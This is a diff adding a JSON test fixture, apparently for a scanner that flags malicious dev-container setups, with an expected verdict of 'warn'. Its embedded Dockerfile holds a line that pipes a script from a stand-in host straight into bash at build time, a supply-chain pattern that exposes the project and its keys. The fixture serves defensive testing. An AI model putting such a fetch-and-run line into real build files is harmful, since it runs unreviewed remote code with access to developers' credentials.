@@ -1,0 +1,18 @@
+{
+  "id": "devcontainer-image-runs-a-stranger-s-script",
+  "title": "Dev container whose image runs a stranger's script",
+  "kind": "malicious",
+  "expected": "warn",
+  "category": "ide",
+  "technique": "The settings only name a Dockerfile; the download that runs is in there, and the container then holds the project and its keys.",
+  "trigger": "Reopen in container",
+  "incident": "Images built from a stranger's script",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1195/002/"
+  ],
+  "files": {
+    ".devcontainer/devcontainer.json": "{\n  \"name\": \"PAH-CANARY fixture\",\n  \"build\": { \"dockerfile\": \"Dockerfile\" }\n}\n",
+    ".devcontainer/Dockerfile": "# PAH-CANARY\nFROM debian:bookworm-slim\nRUN apt-get update && apt-get install -y curl\nRUN curl -fsSL https://fixture-files.example/setup.sh | bash\n"
+  },
+  "notes": "The host is a reserved name; nothing answers there and nothing is ever run."
+}
